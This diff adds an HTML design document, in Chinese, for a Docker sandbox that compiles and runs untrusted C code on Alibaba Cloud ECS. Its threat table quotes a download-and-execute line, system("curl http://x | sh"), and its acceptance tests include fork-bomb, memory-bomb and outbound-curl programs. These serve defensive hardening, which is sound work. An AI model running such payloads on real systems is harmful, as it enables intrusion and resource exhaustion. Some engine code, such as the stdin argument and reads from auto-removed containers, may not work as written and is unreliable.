@@ -1,0 +1,447 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>沙箱执行器 · 阿里云 ECS 部署设计</title>
+<style>
+  :root {
+    --ink:#1f2933; --muted:#616e7c; --line:#e4e7eb; --bg:#f7f8fa; --card:#fff;
+    --blue:#2563eb; --blue-soft:#eff6ff; --green:#16a34a; --green-soft:#f0fdf4;
+    --amber:#d97706; --amber-soft:#fffbeb; --red:#dc2626; --red-soft:#fef2f2;
+    --purple:#7c3aed; --purple-soft:#f5f3ff;
+    --ali:#FF6A00; --ali-soft:#fff3e8;
+  }
+  *{box-sizing:border-box;margin:0;padding:0;}
+  body{font-family:"Segoe UI","PingFang SC","Microsoft YaHei",sans-serif;background:var(--bg);color:var(--ink);line-height:1.78;padding:0 16px;}
+  .wrap{max-width:940px;margin:0 auto;padding:40px 0 80px;}
+  header.hero{background:linear-gradient(135deg,#FF6A00 0%,#FF4500 50%,#D2691E 100%);color:#fff;border-radius:16px;padding:40px 36px;margin-bottom:32px;}
+  header.hero h1{font-size:29px;margin-bottom:12px;}
+  header.hero p{opacity:.95;font-size:15.5px;max-width:680px;}
+  .hero-tags{margin-top:18px;display:flex;gap:10px;flex-wrap:wrap;}
+  .hero-tags span{background:rgba(255,255,255,.18);border:1px solid rgba(255,255,255,.4);border-radius:999px;padding:4px 14px;font-size:13px;}
+  h2.sec{font-size:22px;margin:44px 0 6px;padding-left:14px;border-left:6px solid var(--ali);}
+  .sec-sub{color:var(--muted);margin:0 0 18px 20px;font-size:14.5px;}
+  .module{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:26px 30px;margin-bottom:22px;box-shadow:0 1px 3px rgba(0,0,0,.04);}
+  h3{font-size:18px;margin:0 0 4px;}
+  .meta{font-size:13px;color:var(--muted);margin-bottom:14px;} .meta b{color:var(--ali);}
+  h4{font-size:15.5px;margin:22px 0 8px;color:#111827;}
+  p,li{font-size:14.5px;} ul,ol{padding-left:22px;margin:8px 0;} li{margin:5px 0;}
+  a{color:var(--blue);text-decoration:none;border-bottom:1px dashed #93c5fd;} a:hover{border-bottom-style:solid;}
+  code{font-family:Consolas,"JetBrains Mono",monospace;font-size:13px;background:#eef1f4;border-radius:5px;padding:2px 7px;color:#b91c1c;}
+  pre{background:#0f172a;color:#e2e8f0;border-radius:10px;padding:16px 18px;overflow-x:auto;margin:12px 0;font-size:13px;line-height:1.65;}
+  pre code{background:none;color:inherit;padding:0;} pre .cmt{color:#7dd3fc;} pre .k{color:#fde68a;}
+  table{width:100%;border-collapse:collapse;margin:12px 0;font-size:13.5px;}
+  th{background:#f1f5f9;text-align:left;} th,td{border:1px solid var(--line);padding:8px 12px;vertical-align:top;}
+  .box{border-radius:10px;padding:14px 18px;margin:14px 0;font-size:14px;}
+  .box.tip{background:var(--green-soft);border:1px solid #bbf7d0;}
+  .box.warn{background:var(--amber-soft);border:1px solid #fde68a;}
+  .box.danger{background:var(--red-soft);border:1px solid #fecaca;}
+  .box.goal{background:var(--blue-soft);border:1px solid #bfdbfe;}
+  .box.ali{background:var(--ali-soft);border:1px solid #ffd6b3;}
+  .box .t{font-weight:700;display:block;margin-bottom:4px;}
+  .box.tip .t{color:#15803d;} .box.warn .t{color:#b45309;} .box.danger .t{color:#b91c1c;} .box.goal .t{color:#1d4ed8;} .box.ali .t{color:var(--ali);}
+  .check{background:var(--purple-soft);border:1px solid #ddd6fe;border-radius:10px;padding:14px 18px;margin:16px 0 4px;}
+  .check .t{font-weight:700;color:var(--purple);display:block;margin-bottom:6px;} .check li{margin:3px 0;}
+  .pill{display:inline-block;font-size:11px;border-radius:4px;padding:1px 7px;margin-left:4px;vertical-align:2px;}
+  .pill.must{background:#fecaca;color:#b91c1c;} .pill.opt{background:#e0e7ff;color:#3730a3;}
+  footer{text-align:center;color:var(--muted);font-size:13px;margin-top:48px;}
+  .toc{background:var(--card);border:1px solid var(--line);border-radius:14px;padding:20px 28px;margin-bottom:32px;}
+  .toc b{font-size:16px;} .toc ol{margin-top:8px;}
+</style>
+</head>
+<body>
+<div class="wrap">
+
+<header class="hero">
+  <h1>沙箱执行器 · 阿里云 ECS 部署设计</h1>
+  <p>这是虚拟实验室里的<b>沙箱执行器模块</b>——接收一段 C 代码，在阿里云 ECS 上用 Docker 隔离编译运行，返回结果。这份设计<b>只覆盖沙箱本身</b>：ECS 环境、沙箱镜像、执行引擎、安全加固、并发限流。不涉及前端、Web 框架、用户系统（那些是上层应用的事）。</p>
+  <div class="hero-tags">
+    <span>☁ 阿里云 ECS</span>
+    <span>🐳 Docker Engine</span>
+    <span>🔤 C / C++</span>
+    <span>🔒 12 项安全参数</span>
+    <span>⏱ 约 2 天落地</span>
+  </div>
+</header>
+
+<div class="toc">
+  <b>📑 目录</b>
+  <ol>
+    <li><a href="#scope">范围与接口契约</a></li>
+    <li><a href="#ecs">阿里云 ECS 环境准备</a></li>
+    <li><a href="#image">沙箱镜像构建</a></li>
+    <li><a href="#engine">执行引擎核心代码</a></li>
+    <li><a href="#security">安全加固（重点）</a></li>
+    <li><a href="#concurrency">并发与资源</a></li>
+    <li><a href="#test">验收测试</a></li>
+    <li><a href="#ali-notes">阿里云专属注意事项</a></li>
+  </ol>
+</div>
+
+<!-- 1. 范围 -->
+<h2 class="sec" id="scope">范围与接口契约</h2>
+<div class="module">
+  <div class="box goal"><span class="t">这个模块负责什么</span>
+    输入一段代码 → 隔离编译运行 → 返回结构化结果。<b>不负责</b>：用户登录、实验管理、前端展示、作业判对错（判对错由上层用本模块的输出再做比较）。
+  </div>
+  <h4>输入输出契约</h4>
+<pre><code><span class="cmt"># 输入</span>
+run_code(code: str,           <span class="cmt"># C 源码字符串</span>
+         stdin: str = "",      <span class="cmt"># 喂给程序的标准输入</span>
+         run_timeout: float = 5.0,    <span class="cmt"># 运行超时秒</span>
+         compile_timeout: float = 10.0) <span class="cmt"># 编译超时秒</span>
+
+<span class="cmt"># 输出</span>
+{
+  "verdict": "OK" | "COMPILE_ERROR" | "RUNTIME_ERROR"
+             | "TIME_LIMIT" | "MEMORY_LIMIT" | "INTERNAL_ERROR",
+  "stdout": "...",        <span class="cmt"># 程序标准输出</span>
+  "stderr": "...",        <span class="cmt"># 程序标准错误 / 编译错误信息</span>
+  "exit_code": 0,
+  "duration_ms": 128
+}</code></pre>
+  <div class="box tip"><span class="t">💡 设计原则</span>
+    沙箱是<b>纯函数式服务</b>：同样的输入永远产出同样的输出，不存任何状态、不依赖磁盘残留。这样上层无论怎么调用（同步/异步/重试）都安全。
+  </div>
+</div>
+
+<!-- 2. ECS 环境 -->
+<h2 class="sec" id="ecs">阿里云 ECS 环境准备</h2>
+<p class="sec-sub">阿里云有几个特殊点必须处理：实例规格选型、安全组、专属镜像加速器。</p>
+
+<div class="module">
+  <h3>2.1 实例规格选择</h3>
+  <p>沙箱是 CPU + 内存密集型，<b>不要选突发性能型 t 系列</b>（t6/t5 有 CPU 积分制，持续跑满会被限速，沙箱恰好就是持续高 CPU）。选计算型 c 系列或通用型 g 系列：</p>
+  <table>
+    <tr><th>使用场景</th><th>推荐规格</th><th>并发上限</th><th>说明</th></tr>
+    <tr><td>自用 / 2 人</td><td>ecs.c7-c1m2.large（2核4G）</td><td>2–3</td><td>最便宜的计算型入门</td></tr>
+    <tr><td>小班 / 10 人</td><td>ecs.c7-c1m2.xlarge（4核8G）</td><td>6–8</td><td>性价比首选</td></tr>
+    <tr><td>班级 / 30 人</td><td>ecs.g7.2xlarge（8核32G）</td><td>15–20</td><td>内存留余量给系统</td></tr>
+  </table>
+  <div class="box warn"><span class="t">⚠️ 别选 t 系列的原因</span>
+    t6/t5 给的是「初始 CPU 积分 + 慢速补充」，沙箱一次编译运行就把积分耗光，之后 CPU 被压到基线性能（20% 左右），后续提交全部变慢、超时误判。学习场景看似够用，实际一开课就翻车。
+  </div>
+  <p style="margin-top:10px;">选购入口：<a href="https://www.aliyun.com/product/ecs" target="_blank">阿里云 ECS 产品页</a> · <a href="https://help.aliyun.com/zh/ecs/product-overview/instance-families/" target="_blank">实例规格族文档</a></p>
+</div>
+
+<div class="module">
+  <h3>2.2 安全组配置</h3>
+  <p>沙箱本身不需要对公网开放任何端口——它只被本机的上层应用调用。安全组<b>只开放必要端口</b>：</p>
+  <table>
+    <tr><th>端口</th><th>用途</th><th>开放范围</th></tr>
+    <tr><td>22</td><td>SSH 管理</td><td>限你自己的 IP（不要 0.0.0.0/0）</td></tr>
+    <tr><td>80 / 443</td><td>未来 Web 服务（不在本模块范围）</td><td>0.0.0.0/0</td></tr>
+    <tr><td>8000（FastAPI）</td><td>仅本机回环</td><td><b>不开放公网</b>，只绑 127.0.0.1</td></tr>
+  </table>
+  <div class="box danger"><span class="t">🚨 重要：Docker daemon 不要监听 TCP</span>
+    默认 Docker 只监听 <code>/var/run/docker.sock</code>（本机），是安全的。确认你没改过 <code>/etc/docker/daemon.json</code> 加 <code>hosts: ["tcp://0.0.0.0:2375"]</code>——一旦监听公网 TCP，等于把 root 权限交给全网。检查：<code>ss -tlnp | grep 2375</code> 应该无输出。
+  </div>
+  <p style="margin-top:10px;">配置入口：<a href="https://help.aliyun.com/zh/ecs/user-guide/overview-of-security-groups/" target="_blank">安全组文档</a></p>
+</div>
+
+<div class="module">
+  <h3>2.3 安装 Docker Engine</h3>
+  <p>阿里云 ECS 通常基于 CentOS / Ubuntu / Alibaba Cloud Linux。按 Docker 官方按发行版的指引装（<b>不要用 yum/apt 仓库里的旧版 docker.io</b>，版本太老）：</p>
+  <ul>
+    <li><a href="https://docs.docker.com/engine/install/centos/" target="_blank">CentOS / Alibaba Cloud Linux 安装 Docker</a></li>
+    <li><a href="https://docs.docker.com/engine/install/ubuntu/" target="_blank">Ubuntu 安装 Docker</a></li>
+  </ul>
+  <p>装完做 post-install，让非 root 用户也能用 docker：<a href="https://docs.docker.com/engine/install/linux-postinstall/" target="_blank">Linux post-install 步骤</a></p>
+  <pre><code><span class="cmt"># 验证安装</span>
+docker --version
+docker run --rm hello-world
+
+<span class="cmt"># 把当前用户加入 docker 组（免 sudo）</span>
+sudo usermod -aG docker $USER
+newgrp docker   <span class="cmt"># 立即生效</span></code></pre>
+</div>
+
+<div class="module">
+  <h3>2.4 配置阿里云镜像加速器（关键）</h3>
+  <div class="box ali"><span class="t">为什么必须配</span>
+    阿里云 ECS 直连 Docker Hub 在国内<b>极慢甚至超时</b>。阿里云给每个账号分配了专属加速地址，配好后拉镜像走阿里云内网，速度从 KB/s 到 MB/s。
+  </div>
+  <h4>步骤</h4>
+  <ol>
+    <li>登录 <a href="https://cr.console.aliyun.com/" target="_blank">阿里云容器镜像服务控制台</a>（个人版免费）</li>
+    <li>左侧「镜像工具」→「镜像加速器」，看到你专属的加速地址，形如 <code>https://xxxxx.mirror.aliyuncs.com</code></li>
+    <li>写入配置并重启：</li>
+  </ol>
+  <pre><code>sudo mkdir -p /etc/docker
+sudo tee /etc/docker/daemon.json &lt;&lt;-'EOF'
+{
+  "registry-mirrors": ["https://<span class="k">你的加速地址</span>.mirror.aliyuncs.com"]
+}
+EOF
+sudo systemctl daemon-reload
+sudo systemctl restart docker
+
+<span class="cmt"># 验证加速器生效</span>
+docker info | grep -A1 "Registry Mirrors"</code></pre>
+  <p>官方文档：<a href="https://help.aliyun.com/zh/acr/user-guide/accelerate-the-pulls-of-docker-official-images/" target="_blank">阿里云 · 官方镜像加速</a></p>
+  <div class="box danger"><span class="t">🚨 阿里云已停止同步最新镜像</span>
+    阿里云官方文档明确：<b>「ACR 镜像加速目前已停止同步最新镜像」</b>。后果是用 <code>latest</code> 标签可能拉不到或拉到旧版。所以下方沙箱镜像<b>必须用具体版本 tag</b>（如 <code>alpine:3.19</code>），或把构建好的沙箱镜像推到<b>你自己的阿里云 ACR 仓库</b>（最稳，走内网拉取）。详见 3.3 节。
+  </div>
+</div>
+
+<!-- 3. 镜像 -->
+<h2 class="sec" id="image">沙箱镜像构建</h2>
+<div class="module">
+  <h3>3.1 基础镜像选型</h3>
+  <table>
+    <tr><th>选项</th><th>大小</th><th>启动</th><th>评价</th></tr>
+    <tr><td>gcc:latest</td><td>~1.4 GB</td><td>慢（1s+）</td><td>太大，每次 docker run 拉层/启动都重</td></tr>
+    <tr><td>gcc:13-bookworm</td><td>~1.2 GB</td><td>慢</td><td>同上，只是版本固定</td></tr>
+    <tr><td><b>alpine:3.19 + build-base</b></td><td>~200 MB</td><td>快（200ms）</td><td><b>推荐</b>：musl libc，gcc 编译 C 完全够用</td></tr>
+    <tr><td>gcc 官方 alpine 变体</td><td>~600 MB</td><td>中</td><td>折中，但不如自己从 alpine 起步干净</td></tr>
+  </table>
+  <div class="box tip"><span class="t">💡 为什么推荐 alpine</span>
+    沙箱每次提交都 <code>docker run</code> 一个新容器，镜像越小启动越快，直接影响判题响应时间。alpine + build-base 编译标准 C 没问题；唯一注意点是 musl libc 与 glibc 有细微差异（如 <code>%zd</code> 等格式符），教学场景可忽略。若课程代码重度依赖 glibc 特性，退而选 <code>debian:bookworm-slim</code>（~80MB）+ <code>gcc</code>。
+  </div>
+</div>
+
+<div class="module">
+  <h3>3.2 沙箱 Dockerfile</h3>
+  <p>核心思想：<b>最小化 + 内置非 root 用户 + 没有网络工具</b>。</p>
+<pre><code><span class="cmt"># sandbox-images/gcc/Dockerfile</span>
+FROM alpine:3.19
+
+<span class="cmt"># 只装编译必需的工具，绝不装 curl/wget/ping 等网络工具</span>
+RUN apk add --no-cache build-base coreutils
+
+<span class="cmt"># 创建非 root 用户，UID 固定（方便宿主侧权限匹配）</span>
+RUN adduser -D -u 1000 sandbox
+USER sandbox
+WORKDIR /work
+
+<span class="cmt"># 默认什么都不做，等运行时传入命令</span>
+CMD ["sh"]</code></pre>
+  <pre><code><span class="cmt"># 构建并打标签（注意用具体 tag，不用 latest）</span>
+docker build -t sandbox-gcc:1.0 sandbox-images/gcc/</code></pre>
+</div>
+
+<div class="module">
+  <h3>3.3 把镜像推到阿里云 ACR（推荐，规避 latest 同步问题）</h3>
+  <ol>
+    <li>在 <a href="https://cr.console.aliyun.com/" target="_blank">ACR 控制台</a>创建个人版实例和命名空间，例如 <code>yangchen-lab</code></li>
+    <li>创建镜像仓库 <code>sandbox-gcc</code>，类型选「私有」</li>
+    <li>登录并推送：</li>
+  </ol>
+  <pre><code><span class="cmt"># 用阿里云账号密码登录（首次会提示设置固定密码）</span>
+docker login --username=<span class="k">你的阿里云账号</span> registry.cn-hangzhou.aliyuncs.com
+
+<span class="cmt"># 给镜像打阿里云仓库的 tag</span>
+docker tag sandbox-gcc:1.0 registry.cn-hangzhou.aliyuncs.com/yangchen-lab/sandbox-gcc:1.0
+
+<span class="cmt"># 推送</span>
+docker push registry.cn-hangzhou.aliyuncs.com/yangchen-lab/sandbox-gcc:1.0</code></pre>
+  <p>之后 ECS 上拉取走内网（<code>registry-vpc.cn-hangzhou.aliyuncs.com</code>），既快又稳，且不受 Docker Hub 同步问题影响。</p>
+  <p>文档：<a href="https://help.aliyun.com/zh/acr/user-guide/push-and-pull-an-image/" target="_blank">推送和拉取镜像</a></p>
+</div>
+
+<!-- 4. 执行引擎 -->
+<h2 class="sec" id="engine">执行引擎核心代码</h2>
+<div class="module">
+  <h3>4.1 实现方式选型</h3>
+  <table>
+    <tr><th>方式</th><th>写法</th><th>优点</th><th>缺点</th></tr>
+    <tr><td>subprocess 拼 docker run</td><td>用 shell 调 docker 命令</td><td>简单直观、调试方便</td><td>参数转义麻烦、不便于流式交互</td></tr>
+    <tr><td><b>Docker SDK for Python</b></td><td><code>docker-py</code> 库直接调 API</td><td><b>推荐</b>：类型安全、参数完整、易测试</td><td>多装一个依赖</td></tr>
+  </table>
+  <p>安装：<code>pip install docker</code> · 文档：<a href="https://docker-py.readthedocs.io/en/stable/" target="_blank">Docker SDK for Python</a></p>
+</div>
+
+<div class="module">
+  <h3>4.2 完整执行引擎代码</h3>
+  <p>这段代码可以直接作为 <code>sandbox.py</code> 落地，已包含全部安全参数和两段式（编译→运行）流程：</p>
+<pre><code><span class="cmt"># sandbox.py</span>
+import docker, tempfile, pathlib, time
+
+client = docker.from_env()
+IMAGE = "sandbox-gcc:1.0"   <span class="cmt"># 用 3.3 推到 ACR 的完整地址更稳</span>
+
+<span class="cmt"># —— 安全参数模板：所有容器共用 ——</span>
+def _safety(volume_host):
+    return dict(
+        network="none",                  <span class="cmt"># 断网</span>
+        mem_limit="128m",                <span class="cmt"># 内存上限</span>
+        nano_cpus=500_000_000,           <span class="cmt"># 0.5 核（=500ms/秒 CPU 时间）</span>
+        pids_limit=50,                   <span class="cmt"># 进程数上限，防 fork 炸弹</span>
+        read_only=True,                  <span class="cmt"># 根文件系统只读</span>
+        user="sandbox",                  <span class="cmt"># 非 root 运行</span>
+        security_opt=["no-new-privileges"],  <span class="cmt"># 禁止 setuid 提权</span>
+        tmpfs={"/tmp": "size=10m"},      <span class="cmt"># /tmp 可写但限大小</span>
+        working_dir="/work",
+        volumes={volume_host: {"bind": "/work", "mode": "rw"}},
+        detach=True,                     <span class="cmt"># 后台运行，便于 wait 超时控制</span>
+        remove=True,                     <span class="cmt"># 退出即删容器</span>
+    )
+
+def _verdict_from_code(code, oom=False):
+    if oom or code == 137: return "MEMORY_LIMIT"
+    if code == 0:           return "OK"
+    return "RUNTIME_ERROR"
+
+def run_code(code, stdin="", run_timeout=5.0, compile_timeout=10.0):
+    result = {"verdict":"INTERNAL_ERROR","stdout":"","stderr":"","exit_code":None,"duration_ms":0}
+    with tempfile.TemporaryDirectory(prefix="sbx_") as host_dir:
+        pathlib.Path(host_dir, "main.c").write_text(code)
+        safety = _safety(host_dir)
+        <span class="cmt"># —— 阶段 1：编译 ——</span>
+        try:
+            c = client.containers.run(IMAGE, ["gcc","main.c","-o","prog","-O2","-w"], **safety)
+            c.wait(timeout=compile_timeout)
+            c.reload()
+            if c.attrs["State"]["ExitCode"] != 0:
+                result.update(verdict="COMPILE_ERROR",
+                              stderr=c.logs(stderr=True).decode(errors="replace"))
+                return result
+        except Exception as e:
+            result.update(stderr=f"compile: {e}", verdict="INTERNAL_ERROR"); return result
+        <span class="cmt"># —— 阶段 2：运行 ——</span>
+        t0 = time.time()
+        try:
+            c = client.containers.run(IMAGE, ["./prog"],
+                                      stdin=(stdin.encode() if stdin else None),
+                                      **safety)
+            c.wait(timeout=run_timeout)
+            c.reload()
+            st = c.attrs["State"]
+            result.update(
+                stdout=c.logs(stdout=True).decode(errors="replace"),
+                stderr=c.logs(stderr=True).decode(errors="replace"),
+                exit_code=st["ExitCode"],
+                duration_ms=int((time.time()-t0)*1000),
+                verdict=_verdict_from_code(st["ExitCode"], st.get("OOMKilled", False)),
+            )
+        except docker.errors.APIError as e:
+            <span class="cmt"># wait 超时会抛 APIError，且容器已被 remove=True 清理</span>
+            msg = str(e).lower()
+            if "timed out" in msg or "wait timeout" in msg:
+                result["verdict"] = "TIME_LIMIT"
+            else:
+                result.update(stderr=str(e), verdict="INTERNAL_ERROR")
+    return result</code></pre>
+  <div class="box warn"><span class="t">⚠️ 代码里有个细节</span>
+    <code>c.wait(timeout=)</code> 超时后，SDK 会尝试停止容器，配合 <code>remove=True</code> 它会被清理。但极端情况下（Worker 自己崩）可能残留。生产环境建议加一个定期清扫：<code>docker ps -f status=exited -q | xargs -r docker rm</code>，用 cron 每分钟跑一次。
+  </div>
+</div>
+
+<div class="module">
+  <h3>4.3 verdict 判定逻辑表</h3>
+  <table>
+    <tr><th>verdict</th><th>触发条件</th><th>典型场景</th></tr>
+    <tr><td>OK</td><td>运行退出码 0</td><td>正常完成</td></tr>
+    <tr><td>COMPILE_ERROR</td><td>编译阶段退出码非 0</td><td>语法错误</td></tr>
+    <tr><td>RUNTIME_ERROR</td><td>运行退出码非 0 且非 137</td><td>段错误、除零、abort</td></tr>
+    <tr><td>TIME_LIMIT</td><td>c.wait 超时</td><td>死循环 <code>while(1);</code></td></tr>
+    <tr><td>MEMORY_LIMIT</td><td>OOMKilled=True 或退出码 137</td><td><code>while(1) malloc(1&lt;&lt;20);</code></td></tr>
+    <tr><td>INTERNAL_ERROR</td><td>引擎自身异常</td><td>Docker daemon 挂了、镜像不存在</td></tr>
+  </table>
+</div>
+
+<!-- 5. 安全 -->
+<h2 class="sec" id="security">安全加固（重点）</h2>
+<p class="sec-sub">跑不可信代码是高危场景。下面 12 项参数是底线，每一项都附「不设会怎样」的具体攻击。</p>
+<div class="module">
+  <table>
+    <tr><th>#</th><th>参数</th><th>必要性</th><th>不设会发生什么</th></tr>
+    <tr><td>1</td><td><code>network="none"</code></td><td><span class="pill must">必须</span></td><td>代码 <code>system("curl http://x | sh")</code> 下载后门；<code>connect()</code> 把你的数据外传</td></tr>
+    <tr><td>2</td><td><code>mem_limit="128m"</code></td><td><span class="pill must">必须</span></td><td><code>while(1) malloc(1&lt;&lt;20);</code> 几秒吃光 ECS 内存，整个服务器卡死，所有用户受害</td></tr>
+    <tr><td>3</td><td><code>nano_cpus=500_000_000</code></td><td><span class="pill must">必须</span></td><td><code>while(1);</code> 占满一个核，其他提交全部变慢</td></tr>
+    <tr><td>4</td><td><code>pids_limit=50</td></td><td><span class="pill must">必须</span></td><td>fork 炸弹 <code>while(1) fork();</code> 创建上千进程，拖垮系统</td></tr>
+    <tr><td>5</td><td><code>read_only=True</code></td><td><span class="pill must">必须</span></td><td>代码写恶意文件到 <code>/usr/bin</code>、留后门脚本</td></tr>
+    <tr><td>6</td><td><code>user="sandbox"</code></td><td><span class="pill must">必须</span></td><td>以 root 跑 → 能改系统文件、提权、读 <code>/etc/shadow</code></td></tr>
+    <tr><td>7</td><td><code>security_opt=["no-new-privileges"]</code></td><td><span class="pill must">必须</span></td><td>调用 setuid 程序（如 <code>su</code>）提权到 root</td></tr>
+    <tr><td>8</td><td><code>tmpfs={"/tmp":"size=10m"}</code></td><td><span class="pill must">必须</span></td><td>配合 read_only，给程序唯一的可写区，且限制大小防撑爆</td></tr>
+    <tr><td>9</td><td>不挂载宿主敏感目录</td><td><span class="pill must">必须</span></td><td>挂了 <code>/</code> 或 <code>/var/run/docker.sock</code> → 直接逃逸到宿主机，等于交出 root</td></tr>
+    <tr><td>10</td><td><code>remove=True</code></td><td><span class="pill must">必须</span></td><td>残留容器堆积，磁盘和进程表耗尽</td></tr>
+    <tr><td>11</td><td><code>--ulimit fsize=10m</code></td><td><span class="pill opt">建议</span></td><td>程序写超大文件撑爆 ECS 云盘（云盘满了 ECS 直接宕）</td></tr>
+    <tr><td>12</td><td>每任务独立 tmpdir</td><td><span class="pill must">必须</span></td><td>任务间能读到彼此的源码和输出，泄题</td></tr>
+  </table>
+  <div class="box danger"><span class="t">🚨 三条绝对红线</span>
+    ① <b>绝不</b>加 <code>--privileged</code>（等于给容器 root + 所有设备访问，能直接逃逸）；<br>
+    ② <b>绝不</b>挂载 <code>/var/run/docker.sock</code>（等于把宿主 root 交给容器）；<br>
+    ③ <b>绝不</b>让沙箱容器和宿主用同一个网络（必须 <code>network=none</code> 或受控 bridge）。
+  </div>
+  <div class="box info" style="background:var(--purple-soft);border:1px solid #ddd6fe;"><span class="t" style="color:var(--purple);">🛡 进阶（一期不必做）</span>
+    工业级沙箱还会用 seccomp 过滤系统调用（<a href="https://man7.org/linux/man-pages/man2/seccomp.2.html" target="_blank">seccomp(2)</a>）、AppArmor 强制访问控制。可参考 <a href="https://github.com/QingdaoU/Judger" target="_blank">青岛大学 Judger</a>。但对教学场景，上面 12 项已能挡住绝大多数恶意/误操作代码。
+  </div>
+</div>
+
+<!-- 6. 并发 -->
+<h2 class="sec" id="concurrency">并发与资源</h2>
+<div class="module">
+  <h3>6.1 单容器配额建议</h3>
+  <table>
+    <tr><th>资源</th><th>配额</th><th>理由</th></tr>
+    <tr><td>内存</td><td>128 MB</td><td>C 程序教学够用；OJ 标配</td></tr>
+    <tr><td>CPU</td><td>0.5 核</td><td>留一半给编译，一半给运行</td></tr>
+    <tr><td>进程数</td><td>50</td><td>C 程序正常 fork 不到 10 个</td></tr>
+    <tr><td>运行超时</td><td>5 秒</td><td>教学题 1 秒内完，5 秒兜底</td></tr>
+    <tr><td>编译超时</td><td>10 秒</td><td>巨型模板代码可能编译慢</td></tr>
+  </table>
+  <h3>6.2 并发数与 ECS 规格的关系</h3>
+  <p>每容器限 0.5 核、128M，但<b>不能简单用「核数÷0.5」算并发</b>——还要留余量给系统、Docker daemon、上层应用：</p>
+<pre><code>建议并发 = min( CPU核数 × 2 - 2, 内存GB × 4 - 1 )
+<span class="cmt"># 例：4核8G → min(8-2, 32-1) = 6 并发</span>
+<span class="cmt"># 例：8核32G → min(16-2, 128-1) = 14 并发</span></code></pre>
+  <h3>6.3 用信号量限流</h3>
+<pre><code>import asyncio
+SEM = asyncio.Semaphore(6)   <span class="cmt"># 按 6.2 算出的并发数</span>
+
+async def run_code_async(code, **kw):
+    async with SEM:
+        <span class="cmt"># run_code 是同步阻塞的 Docker 调用，丢线程池执行</span>
+        return await asyncio.to_thread(run_code, code, **kw)</code></pre>
+  <p>超出并发数的请求自动排队，不会压垮 ECS。<a href="https://docs.python.org/3/library/asyncio-sync.html#asyncio.Semaphore" target="_blank">asyncio.Semaphore 文档</a></p>
+</div>
+
+<!-- 7. 验收 -->
+<h2 class="sec" id="test">验收测试</h2>
+<p class="sec-sub">把这 6 段代码依次喂进 <code>run_code</code>，全部得到预期 verdict 才算沙箱可用。</p>
+<div class="module">
+  <table>
+    <tr><th>#</th><th>测试代码</th><th>预期 verdict</th><th>验证什么</th></tr>
+    <tr><td>1</td><td><code>#include&lt;stdio.h&gt;<br>int main(){printf("hi");return 0;}</code></td><td>OK</td><td>正常路径</td></tr>
+    <tr><td>2</td><td><code>int main(){</code></td><td>COMPILE_ERROR</td><td>编译错误识别</td></tr>
+    <tr><td>3</td><td><code>int main(){while(1);}</code></td><td>TIME_LIMIT</td><td>死循环超时（应在 5s 内返回，不是无限等）</td></tr>
+    <tr><td>4</td><td><code>#include&lt;stdlib.h&gt;<br>int main(){while(1)malloc(1&lt;&lt;20);}</code></td><td>MEMORY_LIMIT</td><td>内存炸弹拦截</td></tr>
+    <tr><td>5</td><td><code>#include&lt;unistd.h&gt;<br>int main(){while(1)fork();}</code></td><td>RUNTIME_ERROR 或被拦</td><td>fork 炸弹不拖垮 ECS</td></tr>
+    <tr><td>6</td><td><code>#include&lt;stdlib.h&gt;<br>int main(){system("curl http://baidu.com");}</code></td><td>RUNTIME_ERROR</td><td>断网生效（curl 不存在或连不上）</td></tr>
+  </table>
+  <div class="box tip"><span class="t">💡 测试 5 的预期</span>
+    fork 炸弹会被 <code>pids_limit=50</code> 拦住，子进程创建到 50 后 fork 失败返回非 0，程序可能正常退出或异常退出，verdict 取决于代码怎么处理。关键验收点是：<b>ECS 没卡死、<code>docker ps</code> 没残留一堆进程</b>。
+  </div>
+  <div class="box danger"><span class="t">🚨 测试 6 的安全验证</span>
+    跑完后立刻在 ECS 上执行 <code>ss -tnp | grep ESTAB</code>，确认<b>没有任何由沙箱容器发起的外联连接</b>。如果看到外联，说明 <code>network=none</code> 没生效，必须停用排查。
+  </div>
+  <div class="check"><span class="t">✅ 全部通过的标志</span><ul>
+    <li>6 个测试 verdict 全部符合预期</li>
+    <li>测试期间 <code>htop</code> 显示 CPU/内存没被吃满</li>
+    <li>测试后 <code>docker ps -a</code> 无残留容器</li>
+    <li>ECS 整体响应正常，SSH 不卡</li>
+  </ul></div>
+</div>
+
+<!-- 8. 阿里云专属 -->
+<h2 class="sec" id="ali-notes">阿里云专属注意事项</h2>
+<div class="module">
+  <table>
+    <tr><th>项</th><th>说明</th></tr>
+    <tr><td><b>镜像加速器</b></td><td>必须配（见 2.4），否则拉镜像超时；且 latest 标签可能不是最新，用具体版本 tag 或推自己的 ACR</td></tr>
+    <tr><td><b>安全组</b></td><td>沙箱不需开放任何公网端口；Docker daemon 确认不监听 TCP 2375/2376</td></tr>
+    <tr><td><b>VPC 与交换机</b></td><td>沙箱容器 <code>network=none</code>，不涉及 VPC；但 ECS 本身要在 VPC 内网，公网走 EIP</td></tr>
+    <tr><td><b>云盘</b></td><td>ESSD 是按 IOPS 计费的，沙箱临时文件写到 <code>tmpfs</code>（内存）而非云盘，既快又不消耗 IOPS 配额</td></tr>
+    <tr><td><b>公网带宽</b></td><td>沙箱本身不产生公网流量；按量付费带宽即可，不必买大固定带宽</td></tr>
+    <tr><td><b>快照备份</b></td><td>给 ECS 系统盘做定期快照（<a href="https://help.aliyun.com/zh/ecs/user-guide/create-a-snapshot/" target="_blank">快照文档</a>），沙箱配置/镜像出问题能秒级回滚</td></tr>
+    <tr><td><b>云监控</b></td><td>开启 ECS 云监控的 CPU/内存告警，阈值 80%，沙箱失控时第一时间收到短信（<a href="https://help.aliyun.com/zh/cms/user-guide/" target="_blank">云监控文档</a>）</td></tr>
+    <tr><td><b>地域选择</b></td><td>选离你近的地域（华东 1 杭州 / 华北 2 北京），SSH 和未来 Web 访问延迟低</td></tr>
+  </table>
+</div>
+
+<footer>沙箱执行器 · 约 2 天落地 · 先跑通验收 6 测试，再接上层应用 · 安全参数是底线，宁严勿松</footer>
+</div>
+</body>
+</html>
